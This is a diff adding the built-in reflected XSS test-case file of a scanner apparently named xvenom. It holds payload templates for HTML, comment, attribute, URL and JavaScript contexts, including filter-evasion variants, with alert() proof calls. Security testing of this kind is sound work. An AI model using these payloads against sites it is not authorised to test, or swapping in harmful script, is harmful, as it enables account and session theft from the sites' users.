@@ -1,0 +1,205 @@
+# xvenom built-in test cases, reflected XSS (v0.1)
+#
+# Each test case:
+#   id        <type>-<context>-<number>; R = reflected
+#   contexts  context tags it targets (see docs/test-cases.md)
+#   payload   template; {{XSS}} -> proof call alert(<token>), {{XSS_BT}} -> alert`<token>`,
+#             {{TOKEN}} -> the numeric token, {{TAG}} -> the enclosing raw-text element
+#   proves    what a pass proves
+#   requires  optional: characters that must come back raw (computed from the payload if omitted)
+#
+# Proof payloads are benign: they only call alert() with the test case's token.
+version: 1
+test_cases:
+  # ---------------------------------------------------------------- HTML text
+  - id: R-HTML-TAG-001
+    contexts: [html]
+    payload: '<img src=x onerror={{XSS}}>'
+    proves: an element with an event handler can be injected into HTML text
+  - id: R-HTML-TAG-002
+    contexts: [html]
+    payload: '<svg onload={{XSS}}>'
+    proves: an SVG element whose onload runs as the page is parsed can be injected
+  - id: R-HTML-TAG-003
+    contexts: [html]
+    payload: '<svg/onload={{XSS}}>'
+    proves: an element can be injected without spaces
+  - id: R-HTML-TAG-004
+    contexts: [html]
+    payload: '<details open ontoggle={{XSS}}>'
+    proves: a details element whose ontoggle fires without interaction can be injected
+  - id: R-HTML-TAG-005
+    contexts: [html]
+    payload: '<script>{{XSS}}</script>'
+    proves: a script element can be injected into HTML text
+  - id: R-HTML-TAG-006
+    contexts: [html]
+    payload: '<ImG sRc=x OnErRoR={{XSS}}>'
+    proves: a mixed-case element and handler pass the filter
+  - id: R-HTML-TAG-007
+    contexts: [html]
+    payload: '<img src=x onerror={{XSS_BT}}>'
+    proves: an event handler without parentheses can be injected
+  - id: R-HTML-TAG-008
+    contexts: [html]
+    payload: '<input autofocus onfocus={{XSS}}>'
+    proves: an autofocused input whose onfocus fires on load can be injected
+  - id: R-HTML-TAG-009
+    contexts: [html]
+    payload: '<video><source onerror={{XSS}}>'
+    proves: a media source error handler can be injected
+
+  # ---------------------------------------------------------------- HTML comment
+  - id: R-HTML-CMT-001
+    contexts: [comment]
+    payload: '--><svg onload={{XSS}}>'
+    proves: the HTML comment can be closed and an element injected after it
+  - id: R-HTML-CMT-002
+    contexts: [comment]
+    payload: '--!><svg onload={{XSS}}>'
+    proves: the HTML comment can be closed with --!> and an element injected
+
+  # ---------------------------------------------------------------- title / textarea / style
+  - id: R-HTML-RAW-001
+    contexts: [rcdata, rawtext]
+    payload: '</{{TAG}}><svg onload={{XSS}}>'
+    proves: the raw-text element can be closed and an element injected after it
+  - id: R-HTML-RAW-002
+    contexts: [rcdata, rawtext]
+    payload: '</{{TAG}}><img src=x onerror={{XSS}}>'
+    proves: the raw-text element can be closed and an image handler injected
+
+  # ---------------------------------------------------------------- double-quoted attribute
+  - id: R-ATTR-DQ-001
+    contexts: [attr-dq]
+    payload: '"><svg onload={{XSS}}>'
+    proves: the double-quoted attribute and its tag can be closed and an element injected
+  - id: R-ATTR-DQ-002
+    contexts: [attr-dq]
+    payload: '"><img src=x onerror={{XSS}}>'
+    proves: the double-quoted attribute and its tag can be closed and an image handler injected
+  - id: R-ATTR-DQ-003
+    contexts: [attr-dq]
+    payload: '"><script>{{XSS}}</script>'
+    proves: the double-quoted attribute and its tag can be closed and a script injected
+  - id: R-ATTR-DQ-004
+    contexts: [attr-dq]
+    payload: '" autofocus onfocus={{XSS}} x="'
+    proves: a double-quoted attribute can be closed and an event handler added to the element
+  - id: R-ATTR-DQ-005
+    contexts: [attr-dq]
+    payload: '" tabindex=1 autofocus onfocus={{XSS}} x="'
+    proves: a focus handler can be added to a non-input element through a double-quoted attribute
+  - id: R-ATTR-DQ-006
+    contexts: [attr-dq]
+    payload: '"autofocus/onfocus={{XSS}}//'
+    proves: a double-quoted attribute can be closed and a handler added without spaces
+  - id: R-ATTR-DQ-007
+    contexts: [attr-dq]
+    payload: '" autofocus onfocus={{XSS_BT}} x="'
+    proves: a handler without parentheses can be added through a double-quoted attribute
+
+  # ---------------------------------------------------------------- single-quoted attribute
+  - id: R-ATTR-SQ-001
+    contexts: [attr-sq]
+    payload: "'><svg onload={{XSS}}>"
+    proves: the single-quoted attribute and its tag can be closed and an element injected
+  - id: R-ATTR-SQ-002
+    contexts: [attr-sq]
+    payload: "'><img src=x onerror={{XSS}}>"
+    proves: the single-quoted attribute and its tag can be closed and an image handler injected
+  - id: R-ATTR-SQ-003
+    contexts: [attr-sq]
+    payload: "' autofocus onfocus={{XSS}} x='"
+    proves: a single-quoted attribute can be closed and an event handler added to the element
+  - id: R-ATTR-SQ-004
+    contexts: [attr-sq]
+    payload: "' tabindex=1 autofocus onfocus={{XSS}} x='"
+    proves: a focus handler can be added to a non-input element through a single-quoted attribute
+  - id: R-ATTR-SQ-005
+    contexts: [attr-sq]
+    payload: "'autofocus/onfocus={{XSS}}//"
+    proves: a single-quoted attribute can be closed and a handler added without spaces
+
+  # ---------------------------------------------------------------- unquoted attribute / inside a tag
+  - id: R-ATTR-UQ-001
+    contexts: [attr-uq, tag]
+    payload: 'x autofocus onfocus={{XSS}} '
+    proves: an event handler can be added through an unquoted attribute value
+  - id: R-ATTR-UQ-002
+    contexts: [attr-uq, tag]
+    payload: 'x tabindex=1 autofocus onfocus={{XSS}} '
+    proves: a focus handler can be added to a non-input element through an unquoted attribute
+  - id: R-ATTR-UQ-003
+    contexts: [attr-uq, tag]
+    payload: '><svg onload={{XSS}}>'
+    proves: the tag can be closed from an unquoted attribute and an element injected
+
+  # ---------------------------------------------------------------- URL attribute (href, src, action, ...)
+  - id: R-ATTR-URL-001
+    contexts: [attr-url]
+    payload: 'javascript:{{XSS}}'
+    proves: 'a javascript: URL is accepted in a link or frame attribute'
+    interaction: click
+  - id: R-ATTR-URL-002
+    contexts: [attr-url]
+    payload: 'JaVaScRiPt:{{XSS}}'
+    proves: 'a mixed-case javascript: URL passes the scheme filter'
+    interaction: click
+  - id: R-ATTR-URL-003
+    contexts: [attr-url]
+    payload: 'javascript:{{XSS_BT}}'
+    proves: 'a javascript: URL without parentheses is accepted'
+    interaction: click
+
+  # ---------------------------------------------------------------- JavaScript string / code
+  - id: R-JS-DQ-001
+    contexts: [js-dq]
+    payload: '";{{XSS}}//'
+    proves: a double-quoted JavaScript string can be closed and a statement added
+  - id: R-JS-DQ-002
+    contexts: [js-dq]
+    payload: '"-{{XSS}}-"'
+    proves: a double-quoted JavaScript string can be closed and an expression added
+  - id: R-JS-DQ-003
+    contexts: [js-dq]
+    payload: '\";{{XSS}}//'
+    requires: ['\', ';', '(', ')', '/']
+    proves: the quote escaping can be defeated with a backslash in a double-quoted string
+  - id: R-JS-SQ-001
+    contexts: [js-sq]
+    payload: "';{{XSS}}//"
+    proves: a single-quoted JavaScript string can be closed and a statement added
+  - id: R-JS-SQ-002
+    contexts: [js-sq]
+    payload: "'-{{XSS}}-'"
+    proves: a single-quoted JavaScript string can be closed and an expression added
+  - id: R-JS-SQ-003
+    contexts: [js-sq]
+    payload: "\\';{{XSS}}//"
+    requires: ['\', ';', '(', ')', '/']
+    proves: the quote escaping can be defeated with a backslash in a single-quoted string
+  - id: R-JS-TPL-001
+    contexts: [js-tpl]
+    payload: '${{{XSS}}}'
+    proves: an expression can be evaluated inside a JavaScript template literal
+  - id: R-JS-CODE-001
+    contexts: [js-code]
+    payload: '{{XSS}}'
+    proves: input is evaluated directly as JavaScript code
+  - id: R-JS-CODE-002
+    contexts: [js-code]
+    payload: '1-{{XSS}}-1'
+    proves: input is evaluated as part of a JavaScript expression
+  - id: R-JS-CMT-001
+    contexts: [js-comment-block]
+    payload: '*/{{XSS}}/*'
+    proves: a JavaScript block comment can be closed and code added
+  - id: R-JS-BRK-001
+    contexts: [script]
+    payload: '</script><svg onload={{XSS}}>'
+    proves: the script element can be closed from inside it and an element injected
+  - id: R-JS-BRK-002
+    contexts: [script]
+    payload: '</ScRiPt><img src=x onerror={{XSS}}>'
+    proves: a mixed-case closing script tag passes the filter
